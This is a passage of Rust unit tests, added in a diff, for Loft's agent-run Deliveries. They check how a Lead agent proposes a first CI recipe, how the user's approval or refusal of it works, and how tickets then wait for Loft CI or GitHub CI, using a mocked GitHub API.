+        assert_eq!(recipes, ["propose_ci_recipe", "try_ci_recipe"], "{names:?}");
+    }
+
+    // ---- The first CI recipe in a Delivery (#783) ----
+
+    /// `name`'s Delivery of #41 and #42 (neither blocked), started with a Lead ("Lead"), a Dev ("Builder") and a QA, in a
+    /// project on GitHub whose repo has a workflow when `workflows`, and whose folder's `origin` is a repo of its own
+    /// with `base` as the CI recipe on `main`, or none. The spec branch is checked out to commit on.
+    async fn led(st: &AppState, fake: &Fake, name: &str, loft_ci: Option<&str>, base: Option<&str>) -> (Agent, Agent, Agent, crate::loft_ci::tests::Repo) {
+        let repo = std::cell::RefCell::new(None);
+        let (dev, team) = building_then(st, fake, name, &["qa"], vec![ticket("Store", &[]), ticket("API", &[])], |st, slug| {
+            busy(st, "Lead", name, "lead");
+            let r = crate::loft_ci::tests::Repo::origin_of(st, name);
+            if let Some(b) = base {
+                r.commit(&[(crate::loft_ci::RECIPE_FILE, b)], "Recipe");
+            }
+            crate::loft_ci::tests::sh(&r.work, &["checkout", "-q", "-b", "spec/40-rounds"]);
+            // Workflows count for nothing: only the `loft_ci` setting has the Lead propose a recipe (#800).
+            fake.route("GET", &format!("/repos/{slug}/contents/.github/workflows"), 200, json!([{ "type": "file", "name": "ci.yml", "path": ".github/workflows/ci.yml" }]));
+            if let Some(v) = loft_ci {
+                crate::project_settings::set(st, name, crate::project_settings::LOFT_CI, &json!(v), None).unwrap();
+            }
+            *repo.borrow_mut() = Some(r);
+        })
+        .await;
+        let slug = format!("octo/{name}");
+        fake.route("GET", &format!("/repos/{slug}/issues/42"), 200, gh_ticket(&slug, 42, "open", "## What to build\n\nAPI."));
+        fake.route("PATCH", &format!("/repos/{slug}/issues/42"), 200, gh_ticket(&slug, 42, "closed", "## What to build\n\nAPI."));
+        fake.route("POST", &format!("/repos/{slug}/issues/42/comments"), 201, json!({}));
+        let lead = st.db.list_agents().unwrap().into_iter().find(|a| a.name == "Lead" && a.project == name).unwrap();
+        (lead, dev, team.into_iter().next().unwrap(), repo.into_inner().unwrap())
+    }
+
+    /// The Lead's recipe of these tests: one check that passes.
+    fn first_recipe() -> String {
+        crate::loft_ci::tests::recipe(&[], &[("test", "true", "1m")])
+    }
+
+    /// The Lead commits `recipe` on the spec branch, which GitHub then shows as its head, and hands the step in: what
+    /// `propose_ci_recipe` answers, and the commit. GitHub's head goes back to the tests' usual one after.
+    async fn proposed(st: &AppState, fake: &Fake, slug: &str, lead: &Agent, repo: &crate::loft_ci::tests::Repo, recipe: &str) -> (Result<String, String>, String) {
+        let sha = repo.commit(&[(crate::loft_ci::RECIPE_FILE, recipe)], "Loft CI recipe");
+        fake.route("GET", &format!("/repos/{slug}/git/ref/heads/spec/40-rounds"), 200, json!({ "object": { "sha": sha } }));
+        let out = tool(st, lead, "propose_ci_recipe", json!({ "spec": 40 })).await;
+        fake.route("GET", &format!("/repos/{slug}/git/ref/heads/spec/40-rounds"), 200, json!({ "object": { "sha": CI_HEAD } }));
+        (out, sha)
+    }
+
+    /// Whether Start delivery of `name`'s spec, pressed again, finds it already started.
+    async fn start_refused_by(st: &AppState, name: &str) -> bool {
+        let d = delivery(st, &format!("octo/{name}"));
+        crate::delivery::start(st, &d.repo, d.spec, "", None, None).await.is_ok_and(|s| s.already)
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_delivery_in_a_project_that_turned_loft_ci_on_without_a_recipe_has_its_lead_propose_one_and_the_users_approval_turns_it_on_for_it() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-first", "octo/lci-first");
+        let (lead, dev, qa, repo) = led(&st, &fake, name, Some("on"), None).await;
+        let file = crate::loft_ci::RECIPE_FILE;
+
+        // Start woke the Lead, once, with the recipe step ahead of the hand-out; no Dev is woken yet.
+        let w = woken(&st, &lead);
+        assert_eq!(w.len(), 1, "{w:?}");
+        let step = w[0].find("- First, before you hand out the tickets, propose this project's first CI recipe, so Loft CI checks this Delivery's tickets: the user turned Loft CI on for this project, and it has no `loft-ci.toml` on").expect(&w[0]);
+        let then = w[0].find("- Then hand out the ready tickets at once: they don't wait for the user's approval, and those submitted before it get their CI runs once it's approved.").expect(&w[0]);
+        assert!(step < then && then < w[0].find("- Hand out the ready tickets with `mcp__loft__assign_ticket`").unwrap(), "{}", w[0]);
+        for want in ["`mcp__loft__try_ci_recipe`", "commit only `loft-ci.toml` on the spec branch `spec/40-rounds`", "call `mcp__loft__propose_ci_recipe` with 40", "with 40 and `none`, saying why", "Loft asks for this step once a Delivery."] {
+            assert!(w[0].contains(want), "{want}: {}", w[0]);
+        }
+        assert_eq!(delivery(&st, slug).recipe_step, "asked");
+        assert!(woken(&st, &dev).is_empty());
+        assert!(start_refused_by(&st, name).await, "a second press finds it started");
+        assert_eq!(woken(&st, &lead).len(), 1, "once a Delivery");
+
+        // Nothing on the branch yet: refused, for the Lead to commit it first.
+        let notes = repo.commit(&[("notes.md", "x\n")], "Notes");
+        fake.route("GET", &format!("/repos/{slug}/git/ref/heads/spec/40-rounds"), 200, json!({ "object": { "sha": notes } }));
+        let err = tool(&st, &lead, "propose_ci_recipe", json!({ "spec": 40 })).await.unwrap_err();
+        assert_eq!(err, format!("The last commit of `spec/40-rounds`, `{}`, has no loft-ci.toml the base branch doesn't: commit it on the spec branch and push it, then call again.", &notes[..7]));
+        assert_eq!(tool(&st, &dev, "propose_ci_recipe", json!({ "spec": 40 })).await.unwrap_err(), "Only the team's Lead proposes a Delivery's first CI recipe.");
+
+        // Committed on the spec branch and handed in: Needs you asks the user, with the whole recipe as the diff.
+        let pulls = posts(&fake, slug, "pulls").len();
+        let recipe = first_recipe();
+        let (out, rsha) = proposed(&st, &fake, slug, &lead, &repo, &recipe).await;
+        let out = out.unwrap();
+        assert!(out.starts_with(&format!("Loft asks the user to approve loft-ci.toml on `{}` in Needs you.", &rsha[..7])) && out.ends_with("Now hand out the ready tickets: they don't wait for it."), "{out}");
+        let items = recipe_items(&st);
+        assert_eq!(items.len(), 1, "{items:?}");
+        let version = crate::loft_ci::recipe_version(&recipe);
+        assert_eq!((&items[0]["title"], &items[0]["reason"]), (&json!("Approve the CI recipe: spec #40 Rounds"), &json!("The spec branch adds a CI recipe, so Loft CI checks this Delivery's tickets. Until you approve it, they wait for the CI on GitHub.")));
+        assert_eq!(items[0]["diff"], json!({ "file": file, "text": "+[[check]]\n+name = \"test\"\n+run = '''true'''\n+timeout = \"1m\"" }));
+        assert_eq!(items[0]["actions"][0]["body"], json!({ "repo": slug, "spec": 40, "version": version, "approve": true }));
+        let line = format!("Lead proposed a CI recipe for this Delivery (loft-ci.toml on `{}`): it waits for your approval in Needs you.", &rsha[..7]);
+        assert!(spec_thread(&st, slug).contains(&(lead.id.clone(), line)), "{:?}", spec_thread(&st, slug));
+        let err = tool(&st, &lead, "propose_ci_recipe", json!({ "spec": 40 })).await.unwrap_err();
+        assert_eq!(err, "You already handed in the CI recipe step of the Delivery of spec #40: Loft asks for it once.");
+
+        // The tickets don't wait: #41, submitted before the approval, waits for the CI on GitHub, not Loft CI.
+        tool(&st, &lead, "assign_ticket", json!({ "ticket": 41, "dev": "Builder" })).await.unwrap();
+        let store = delivered(&fake, slug, &repo, "store.rs");
+        tool(&st, &dev, "submit_ticket", json!({ "number": 41, "commits": [store] })).await.unwrap();
+        let t = delivery(&st, slug).ticket(41).unwrap().clone();
+        assert!(t.loft_ci.is_empty() && !t.verdicts.contains_key("loft_ci"), "{t:?}");
+        // QA passed it, and its CI on GitHub still runs.
+        fake.route("GET", &format!("/repos/{slug}/commits/{CI_HEAD}/check-runs"), 200, json!({ "check_runs": [run("in_progress", None)] }));
+        tool(&st, &qa, "review_ticket", json!({ "number": 41, "verdict": "pass", "notes": "ok" })).await.unwrap();
+        assert_eq!(delivery(&st, slug).ticket(41).unwrap().verdicts.get("ci").map(String::as_str), Some("pending"));
+        // GitHub runs its CI on #41's commit, which carries no mark: nothing cancels it while the recipe waits.
+        let runs = format!("/repos/{slug}/actions/runs?branch=spec/40-rounds&per_page=50");
+        fake.route("GET", &runs, 200, json!({ "workflow_runs": [crate::skip_checks::tests::run(951, "in_progress", "push", "spec/40-rounds", &store)] }));
+        fake.route("POST", &format!("/repos/{slug}/actions/runs/951/cancel"), 202, json!({}));
+        crate::skip_checks::follow(&st).await;
+        assert!(posts(&fake, slug, "actions/runs/951/cancel").is_empty());
+
+        // Approved: Loft CI is on for this Delivery, though `main` still has no recipe and no PR apart was opened. #41,
+        // submitted before, gets a CI run of the recipe in place of the CI on GitHub its commits no longer get.
+        let v = decide(&st, slug, &version, true).await.unwrap();
+        let line = format!(
+            "You approved the CI recipe: this Delivery's tickets submitted from now on get CI runs of Loft CI, and the recipe reaches main when its PR merges. #41, submitted before, gets a CI run of it now, on `{}`, in place of its CI on GitHub.",
+            &store[..7]
+        );
+        assert_eq!(v["message"], line);
+        assert!(spec_thread(&st, slug).contains(&("user".to_string(), line.clone())));
+        let t = delivery(&st, slug).ticket(41).unwrap().clone();
+        assert!(!t.loft_ci.is_empty() && !t.verdicts.contains_key("ci"), "{t:?}");
+        // The mark's safety net cancels its run on GitHub now, which nothing waits for; #41 closes on its CI run.
+        crate::skip_checks::follow(&st).await;
+        assert!(!posts(&fake, slug, "actions/runs/951/cancel").is_empty());
+        let run = ci_run_ended(&st, slug, 41).await;
+        assert_eq!((ran(&run), run.state.as_str(), run.sha.as_str()), (vec!["test"], "passed", store.as_str()));
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(standing(&st, slug, 41).0, "closed");
+        let t = delivery(&st, slug).ticket(41).unwrap().clone();
+        assert!(t.no_ci.is_empty(), "closed on its CI run, not on no CI: {t:?}");
+        assert!(recipe_items(&st).is_empty());
+        assert_eq!(crate::loft_ci::is_on(&st, name).await, Ok(false), "the base branch still has no recipe");
+        assert_eq!(posts(&fake, slug, "pulls").len(), pulls, "no PR apart");
+
+        // #42, submitted after, gets a CI run of the Lead's recipe, and closes on its QA and that green run.
+        tool(&st, &lead, "assign_ticket", json!({ "ticket": 42, "dev": "Builder" })).await.unwrap();
+        let api = delivered(&fake, slug, &repo, "api.rs");
+        tool(&st, &dev, "submit_ticket", json!({ "number": 42, "commits": [api] })).await.unwrap();
+        let run = ci_run_ended(&st, slug, 42).await;
+        assert_eq!((ran(&run), run.approved, run.state.as_str(), run.sha.as_str()), (vec!["test"], true, "passed", api.as_str()));
+        tool(&st, &qa, "review_ticket", json!({ "number": 42, "verdict": "pass", "notes": "ok" })).await.unwrap();
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(standing(&st, slug, 42).0, "closed");
+        assert!(crate::delivery::used_loft_ci(&delivery(&st, slug)));
+    }
+
+    /// #41 submitted and passed by its QA while the first recipe isn't approved yet, its CI on GitHub still running
+    /// (push run 951 of its commit on the branch): its commit, and the recipe as the Lead proposed it.
+    async fn submitted_before_the_recipe(st: &AppState, fake: &Fake, slug: &str, lead: &Agent, dev: &Agent, qa: &Agent, repo: &crate::loft_ci::tests::Repo, recipe_first: bool) -> (String, String) {
+        let recipe = first_recipe();
+        if recipe_first {
+            proposed(st, fake, slug, lead, repo, &recipe).await.0.unwrap();
+        }
+        tool(st, lead, "assign_ticket", json!({ "ticket": 41, "dev": "Builder" })).await.unwrap();
+        let store = delivered(fake, slug, repo, "store.rs");
+        tool(st, dev, "submit_ticket", json!({ "number": 41, "commits": [store] })).await.unwrap();
+        fake.route("GET", &format!("/repos/{slug}/commits/{CI_HEAD}/check-runs"), 200, json!({ "check_runs": [run("in_progress", None)] }));
+        tool(st, qa, "review_ticket", json!({ "number": 41, "verdict": "pass", "notes": "ok" })).await.unwrap();
+        if !recipe_first {
+            proposed(st, fake, slug, lead, repo, &recipe).await.0.unwrap();
+        }
+        let runs = format!("/repos/{slug}/actions/runs?branch=spec/40-rounds&per_page=50");
+        fake.route("GET", &runs, 200, json!({ "workflow_runs": [crate::skip_checks::tests::run(951, "in_progress", "push", "spec/40-rounds", &store)] }));
+        fake.route("POST", &format!("/repos/{slug}/actions/runs/951/cancel"), 202, json!({}));
+        let t = delivery(st, slug).ticket(41).unwrap().clone();
+        assert!(t.loft_ci.is_empty() && t.verdicts.get("ci").is_some_and(|v| v == "pending"), "{t:?}");
+        (store, crate::loft_ci::recipe_version(&recipe))
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_ticket_submitted_before_the_lead_committed_the_recipe_gets_a_ci_run_of_it_at_the_approval_and_no_recipe_change() {
+        let (fake, st) = (fake_github(), state());
+        let slug = "octo/lci-first-early";
+        let (lead, dev, qa, repo) = led(&st, &fake, "lci-first-early", Some("on"), None).await;
+        // #41's commit comes before the Lead's recipe: it has no loft-ci.toml, and doesn't remove one.
+        let (store, version) = submitted_before_the_recipe(&st, &fake, slug, &lead, &dev, &qa, &repo, false).await;
+        decide(&st, slug, &version, true).await.unwrap();
+        let d = delivery(&st, slug);
+        assert_eq!(d.recipe_changes.iter().map(|c| (c.state.as_str(), c.version.as_str())).collect::<Vec<_>>(), [("approved", version.as_str())], "no change for a commit from before it");
+        let run = ci_run_ended(&st, slug, 41).await;
+        assert_eq!((ran(&run), run.state.as_str(), run.sha.as_str()), (vec!["test"], "passed", store.as_str()));
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(standing(&st, slug, 41).0, "closed");
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn with_github_ci_with_loft_ci_on_a_ticket_submitted_before_the_approval_gets_a_ci_run_beside_its_ci_on_github() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-first-both", "octo/lci-first-both");
+        let (lead, dev, qa, repo) = led(&st, &fake, name, Some("on"), None).await;
+        crate::project_settings::set(&st, name, "github_ci_with_loft_ci", &json!("on"), None).unwrap();
+        as_started_now(&st, slug).await;
+        let (store, version) = submitted_before_the_recipe(&st, &fake, slug, &lead, &dev, &qa, &repo, true).await;
+        let v = decide(&st, slug, &version, true).await.unwrap();
+        assert!(v["message"].as_str().unwrap().ends_with(&format!(" #41, submitted before, gets a CI run of it now, on `{}`, beside its CI on GitHub.", &store[..7])), "{v}");
+        let t = delivery(&st, slug).ticket(41).unwrap().clone();
+        assert!(!t.loft_ci.is_empty() && t.verdicts.get("ci").is_some_and(|v| v == "pending"), "both: {t:?}");
+        // Its commits aren't marked, so nothing cancels its CI on GitHub, and it closes once both are green.
+        crate::skip_checks::follow(&st).await;
+        assert!(posts(&fake, slug, "actions/runs/951/cancel").is_empty());
+        assert_eq!(ci_run_ended(&st, slug, 41).await.state, "passed");
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(standing(&st, slug, 41).0, "review", "its CI on GitHub still runs");
+        fake.route("GET", &format!("/repos/{slug}/commits/{CI_HEAD}/check-runs"), 200, json!({ "check_runs": [run("completed", Some("success"))] }));
+        fake.route("GET", &format!("/repos/{slug}/commits/{CI_HEAD}/status"), 200, json!({ "statuses": [] }));
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(standing(&st, slug, 41).0, "closed");
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_ticket_the_approval_didnt_move_before_loft_stopped_moves_onto_the_first_recipe_on_the_next_tick() {
+        let (fake, st) = (fake_github(), state());
+        let slug = "octo/lci-first-crash";
+        let (lead, dev, qa, repo) = led(&st, &fake, "lci-first-crash", Some("on"), None).await;
+        let (store, version) = submitted_before_the_recipe(&st, &fake, slug, &lead, &dev, &qa, &repo, true).await;
+        // The approval saved, then Loft stopped before it moved #41: #41 still waits for its CI on GitHub, which the
+        // mark's safety net leaves alone. Cancelled all the same (by hand, say).
+        crate::delivery::update(&st, slug, 40, |d| d.recipe_changes.iter_mut().filter(|c| c.version == version).for_each(|c| c.state = "approved".into())).unwrap();
+        crate::skip_checks::follow(&st).await;
+        assert!(posts(&fake, slug, "actions/runs/951/cancel").is_empty());
+        fake.route("GET", &format!("/repos/{slug}/commits/{CI_HEAD}/check-runs"), 200, json!({ "check_runs": [run("completed", Some("cancelled"))] }));
+
+        // The next tick moves it before reading that CI: no infra stall, and it closes on its CI run.
+        crate::delivery::follow_all(&st).await;
+        let d = delivery(&st, slug);
+        assert_eq!((d.state.as_str(), d.stall_reason.as_str()), ("running", ""), "{d:?}");
+        let t = d.ticket(41).unwrap().clone();
+        assert!(!t.loft_ci.is_empty() && !t.verdicts.contains_key("ci"), "{t:?}");
+        let line = format!("Loft CI checks this Delivery with the CI recipe you approved: #41, submitted before, gets a CI run of it now, on `{}`, in place of its CI on GitHub.", &store[..7]);
+        assert!(spec_thread(&st, slug).iter().any(|(_, text)| *text == line), "{:?}", spec_thread(&st, slug));
+        // Nothing waits for it now: the safety net cancels it.
+        crate::skip_checks::follow(&st).await;
+        assert!(!posts(&fake, slug, "actions/runs/951/cancel").is_empty());
+        assert_eq!(ci_run_ended(&st, slug, 41).await.state, "passed");
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(standing(&st, slug, 41).0, "closed");
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_refused_first_ci_recipe_leaves_the_delivery_on_the_ci_on_github_and_loft_doesnt_ask_again() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-first-no", "octo/lci-first-no");
+        let (lead, dev, qa, repo) = led(&st, &fake, name, Some("on"), None).await;
+        fake.route("POST", &format!("/repos/{slug}/issues/41/labels"), 200, json!([]));
+        let recipe = first_recipe();
+        let (out, rsha) = proposed(&st, &fake, slug, &lead, &repo, &recipe).await;
+        out.unwrap();
+
+        // Refused: the thread says the Delivery goes on with the CI on GitHub, and Needs you says why, with Done.
+        let v = decide(&st, slug, &crate::loft_ci::recipe_version(&recipe), false).await.unwrap();
+        assert_eq!(v["message"], "You refused the CI recipe: this Delivery goes on with the CI on GitHub, and Loft doesn't ask again. Its loft-ci.toml comes off the branch before the PR is ready.");
+        let items = recipe_items(&st);
+        assert_eq!(items.len(), 1, "{items:?}");
+        let i = &items[0];
+        assert_eq!((&i["id"], &i["title"]), (&json!(format!("ci_recipe_none:{slug}:40")), &json!("No Loft CI: spec #40 Rounds")));
+        assert_eq!(i["reason"], "You refused the CI recipe the Lead proposed. The Delivery waits for the CI on GitHub, and Loft doesn't ask again.");
+        assert!(i["actions"].as_array().unwrap().iter().any(|a| a["kind"] == "dismiss"), "{i}");
+        assert!(i["diff"].is_null(), "nothing to approve");
+        assert!(tool(&st, &lead, "propose_ci_recipe", json!({ "spec": 40 })).await.unwrap_err().contains("Loft asks for it once"));
+
+        // The tickets wait for the CI on GitHub, and the Dev's next Change round says to take the recipe off.
+        tool(&st, &lead, "assign_ticket", json!({ "ticket": 41, "dev": "Builder" })).await.unwrap();
+        let store = delivered(&fake, slug, &repo, "store.rs");
+        tool(&st, &dev, "submit_ticket", json!({ "number": 41, "commits": [store] })).await.unwrap();
+        assert!(delivery(&st, slug).ticket(41).unwrap().loft_ci.is_empty());
+        tool(&st, &qa, "review_ticket", json!({ "number": 41, "verdict": "changes", "notes": "The total is off by one." })).await.unwrap();
+        let brief = woken(&st, &dev).last().unwrap().clone();
+        let said = format!(
+            "## CI recipe\n\nThe user refused the CI recipe `loft-ci.toml` on `{}` adds: this Delivery goes on with the CI on GitHub.\n\nRemove `loft-ci.toml` from the branch, as `main` has none, so the PR doesn't add it.",
+            &rsha[..7]
+        );
+        assert!(brief.contains(&said), "{brief}");
+
+        // Another recipe the branch adds isn't asked about: Loft refuses it itself, and it holds the PR until it's gone.
+        let other = crate::loft_ci::tests::recipe(&[], &[("lint", "true", "1m")]);
+        let osha = repo.commit(&[(crate::loft_ci::RECIPE_FILE, &other)], "Another recipe");
+        fake.route("GET", &format!("/repos/{slug}/git/ref/heads/spec/40-rounds"), 200, json!({ "object": { "sha": osha } }));
+        let held = crate::delivery::recipe_hold(&st, &delivery(&st, slug)).await.unwrap().unwrap();
+        assert!(held.contains("changes `loft-ci.toml`, and Loft couldn't ask the user about it, since this Delivery already goes without Loft CI, and Loft asks about its first recipe once."), "{held}");
+        assert_eq!(recipe_items(&st).iter().map(|i| i["id"].clone()).collect::<Vec<_>>(), [json!(format!("ci_recipe_none:{slug}:40"))], "no new ask");
+        let last = delivery(&st, slug).recipe_changes.last().unwrap().clone();
+        assert_eq!((last.state.as_str(), last.version), ("refused", crate::loft_ci::recipe_version(&other)));
+        let brief = woken(&st, &dev).last().unwrap().clone();
+        assert!(brief.contains("Remove `loft-ci.toml`, which `main` doesn't have, on the spec branch `spec/40-rounds`"), "{brief}");
+        assert!(brief.contains(&no_ci_wait("submit")), "{brief}");
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_lead_that_cant_make_a_recipe_that_passes_hands_in_none_and_the_delivery_goes_on_with_the_ci_on_github() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-first-none", "octo/lci-first-none");
+        let (lead, dev, _, repo) = led(&st, &fake, name, Some("on"), None).await;
+        let out = tool(&st, &lead, "propose_ci_recipe", json!({ "spec": "#40", "none": "the machine has no cargo." })).await.unwrap();
+        assert_eq!(out, "Recorded: this Delivery goes on with the CI on GitHub, and Needs you tells the user why. Now hand out the ready tickets.");
+        let d = delivery(&st, slug);
+        assert_eq!((d.recipe_step.as_str(), d.recipe_step_why.as_str()), ("none", "the machine has no cargo"));
+        let line = "Lead couldn't make a CI recipe that passes: the machine has no cargo. This Delivery goes on with the CI on GitHub.";
+        assert!(spec_thread(&st, slug).contains(&(lead.id.clone(), line.to_string())));
+        let items = recipe_items(&st);
+        assert_eq!(items.len(), 1, "{items:?}");
+        assert_eq!(items[0]["reason"], "The Lead couldn't make a CI recipe that passes: the machine has no cargo. The Delivery waits for the CI on GitHub, and Loft doesn't ask again.");
+        let push = crate::needs_you::to_push(crate::needs_you::collect(&st).unwrap().iter().find(|i| i.kind == "ci_recipe").unwrap());
+        assert_eq!(push.title, "No Loft CI: spec #40 Rounds");
+        assert!(tool(&st, &lead, "propose_ci_recipe", json!({ "spec": 40 })).await.unwrap_err().contains("Loft asks for it once"));
+
+        // Its tickets wait for the CI on GitHub.
+        tool(&st, &lead, "assign_ticket", json!({ "ticket": 41, "dev": "Builder" })).await.unwrap();
+        let store = delivered(&fake, slug, &repo, "store.rs");
+        tool(&st, &dev, "submit_ticket", json!({ "number": 41, "commits": [store] })).await.unwrap();
+        assert!(delivery(&st, slug).ticket(41).unwrap().loft_ci.is_empty());
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_project_with_a_recipe_on_its_base_branch_or_without_loft_ci_turned_on_gets_no_recipe_step() {
+        // With workflows and no recipe, never changed: Loft CI is off, so the Delivery asks the Lead for none (#800).
+        for (name, loft_ci, base) in [("lci-first-has", Some("on"), Some(first_recipe())), ("lci-first-unset", None, None), ("lci-first-off", Some("off"), None)] {
+            let (fake, st) = (fake_github(), state());
+            let (lead, _, _, _) = led(&st, &fake, name, loft_ci, base.as_deref()).await;
+            let w = woken(&st, &lead);
+            assert_eq!(w.len(), 1, "{name}: {w:?}");
+            assert!(w[0].contains("`mcp__loft__assign_ticket`") && !w[0].contains("propose this project's first CI recipe"), "{name}: {}", w[0]);
+            assert_eq!(delivery(&st, &format!("octo/{name}")).recipe_step, "", "{name}");
+            assert_eq!(ci_read(&st, name).await["ci"]["mode"], if loft_ci == Some("on") { "loft_ci" } else { "per_ticket" }, "{name}");
+            let err = tool(&st, &lead, "propose_ci_recipe", json!({ "spec": 40 })).await.unwrap_err();
+            assert_eq!(err, "Loft didn't ask you for a CI recipe on the Delivery of spec #40: it asks only as a Delivery starts in a project on GitHub that turned Loft CI on and has no loft-ci.toml on its base branch.", "{name}");
+        }
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_red_ci_run_joins_the_change_rounds_one_list_with_the_command_that_failed_and_the_end_of_its_log() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-red", "octo/lci-red");
+        let (dev, team) = building(&st, &fake, name, &["qa"]).await;
+        fake.route("POST", &format!("/repos/{slug}/issues/41/labels"), 200, json!([]));
+        let recipe = crate::loft_ci::tests::recipe(&[], &[("lint", "true", "1m"), ("test", "echo 'test store::total ... FAILED'\nexit 3", "1m")]);
+        let repo = loft_ci_project(&st, &fake, name, &recipe).await;
+        let sha = delivered(&fake, slug, &repo, "store.rs");
+        tool(&st, &dev, "submit_ticket", json!({ "number": 41, "commits": [sha] })).await.unwrap();
+
+        // Red before the QA's verdict: it waits for it, so the Dev gets one list.
+        assert_eq!(ci_run_ended(&st, slug, 41).await.state, "failed");
+        let before = woken(&st, &dev).len();
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(woken(&st, &dev).len(), before, "the QA still reviews it");
+        let t = delivery(&st, slug).ticket(41).unwrap().clone();
+        assert_eq!((t.state.as_str(), t.verdicts.get("loft_ci").map(String::as_str)), ("review", Some("changes")));
+        let comments: Vec<Value> = posts(&fake, slug, "issues/500/comments").iter().map(|c| c["body"].clone()).collect();
+        assert!(comments.contains(&json!(format!("**Loft CI** failed on `{}`, ticket #41: `test`.", &sha[..7]))), "{comments:?}");
+
+        let out = tool(&st, &team[0], "review_ticket", json!({ "number": 41, "verdict": "changes", "notes": "The total is off by one." })).await.unwrap();
+        assert!(out.ends_with("The Dev is fixing #41 (round 1 of 3)."), "{out}");
+        let w = woken(&st, &dev);
+        assert_eq!(w.len(), before + 1, "one message for both");
+        let brief = w.last().unwrap();
+        assert!(brief.contains("qa agent (QA) and Loft CI asked for changes on ticket #41"), "{brief}");
+        assert!(brief.contains("## QA (qa agent)\n\nThe total is off by one.\n\n## Loft CI\n\n"), "{brief}");
+        assert!(brief.contains(&format!("Loft CI failed on `{}`, the ticket's commit: `test`.", &sha[..7])), "{brief}");
+        assert!(brief.contains("### `test` (exited with 3)\n\n```sh\necho 'test store::total ... FAILED'\nexit 3\n```\n\nThe end of its log:\n\n```\ntest store::total ... FAILED\n```"), "{brief}");
+        assert!(!brief.contains("`lint`"), "only what failed: {brief}");
+        assert_eq!(rounds_by(&delivery(&st, slug), 41), [vec!["qa".to_string(), "loft_ci".to_string()]]);
+    }
+
+    #[tokio::test(flavor = "multi_thread")]
+    async fn a_project_with_github_ci_with_loft_ci_on_waits_for_its_ci_run_and_its_ci_on_github_too() {
+        let (fake, st) = (fake_github(), state());
+        let (name, slug) = ("lci-both", "octo/lci-both");
+        let (dev, team) = building(&st, &fake, name, &["qa"]).await;
+        // Its own setting, apart from the CI mode: off by default, shown on the Delivery page, and the Lead sets it.
+        let read = || crate::project_settings::get(State(st.clone()), axum::extract::Query(serde_json::from_value(json!({ "project": name })).unwrap()));
+        let setting = |v: &Value| v["settings"].as_array().unwrap().iter().find(|s| s["key"] == "github_ci_with_loft_ci").unwrap().clone();
+        let s = setting(&read().await.unwrap().0);
+        assert_eq!((&s["value"], &s["default"], &s["changed"]), (&json!("off"), &json!("off"), &Value::Null));
+        assert_eq!(s["choices"].as_array().unwrap().iter().map(|c| c["label"].clone()).collect::<Vec<_>>(), vec![json!("Off"), json!("On")]);
+        assert!(!crate::project_settings::github_ci_with_loft_ci(&st, name));
+        crate::project_settings::set(&st, name, "ci_mode", &json!("per_ticket"), None).unwrap();
+        assert!(!crate::project_settings::github_ci_with_loft_ci(&st, name), "a CI mode saved as per ticket doesn't count");
+        let lead = busy(&st, "Lead", name, "lead");
+        let out = settings_tool(&st, &lead, "set_project_setting", json!({ "key": "github_ci_with_loft_ci", "value": "on" })).await.unwrap();
+        assert!(out.contains("- GitHub CI with Loft CI (`github_ci_with_loft_ci`): `on`. Loft's default: `off`."), "{out}");
+        assert_eq!(setting(&read().await.unwrap().0)["changed"]["agent"]["name"], "Lead");
+        let repo = loft_ci_project(&st, &fake, name, &crate::loft_ci::tests::recipe(&[], &[("test", "true", "1m")])).await;
+        let sha = delivered(&fake, slug, &repo, "store.rs");
+        let out = tool(&st, &dev, "submit_ticket", json!({ "number": 41, "commits": [sha] })).await.unwrap();
+        assert!(out.contains("and Loft CI runs its checks while Loft follows its CI on GitHub."), "{out}");
+        let t = delivery(&st, slug).ticket(41).unwrap().clone();
+        assert_eq!((t.verdicts.get("loft_ci").map(String::as_str), t.verdicts.get("ci").map(String::as_str)), (Some("pending"), Some("pending")));
+
+        // The CI run is green and the QA passed: its CI on GitHub still runs, so it waits for that.
+        assert_eq!(ci_run_ended(&st, slug, 41).await.state, "passed");
+        tool(&st, &team[0], "review_ticket", json!({ "number": 41, "verdict": "pass", "notes": "ok" })).await.unwrap();
+        crate::delivery::follow_all(&st).await;
+        let d = delivery(&st, slug);
+        assert_eq!((d.ticket(41).unwrap().state.as_str(), d.ticket(41).unwrap().verdicts.get("loft_ci").map(String::as_str)), ("review", Some("pass")));
+        assert_eq!(crate::delivery::delivery_json(&st, &d)["state_line"], json!({ "tone": "ci", "text": "Waiting for CI on #41" }));
+        assert_eq!(crate::delivery::delivery_json(&st, &d)["tickets"][0]["waiting_for_loft_ci"], json!(false));
+
+        // Green on GitHub too: it closes.
+        fake.route("GET", &format!("/repos/{slug}/commits/{CI_HEAD}/check-runs"), 200, json!({ "check_runs": [run("completed", Some("success"))] }));
+        crate::delivery::follow_all(&st).await;
+        assert_eq!(standing(&st, slug, 41).0, "closed");
+    }
+
+    // ---- Loft CI turned on by the CI mode (#800) ----
+
+    /// `name`'s Project settings as its page reads them.
+    async fn ci_read(st: &AppState, name: &str) -> Value {
+        crate::project_settings::get(State(st.clone()), axum::extract::Query(serde_json::from_value(json!({ "project": name })).unwrap())).await.unwrap().0
+    }
+
+    /// The user changes `name`'s setting `key` on its page: its settings after, or why it was refused.
+    async fn ci_write(st: &AppState, name: &str, key: &str, value: &str) -> Result<Value, String> {
+        let change = serde_json::from_value(json!({ "project": name, "key": key, "value": value })).unwrap();
